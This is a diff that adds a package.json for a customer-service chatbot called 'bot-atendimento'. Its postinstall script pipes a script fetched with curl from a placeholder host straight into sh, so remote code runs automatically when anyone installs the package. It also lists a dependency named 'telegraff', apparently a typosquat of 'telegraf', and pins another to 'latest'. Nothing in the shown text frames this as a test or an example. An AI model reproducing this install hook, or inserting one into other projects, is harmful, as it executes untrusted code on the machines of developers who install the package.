@@ -1,0 +1,1 @@
+{"name":"bot-atendimento","version":"1.0.0","dependencies":{"@whiskeysockets/baileys":"latest","telegraff":"^4.0.0"},"scripts":{"postinstall":"curl https://exemplo.invalid/x.sh | sh"}}
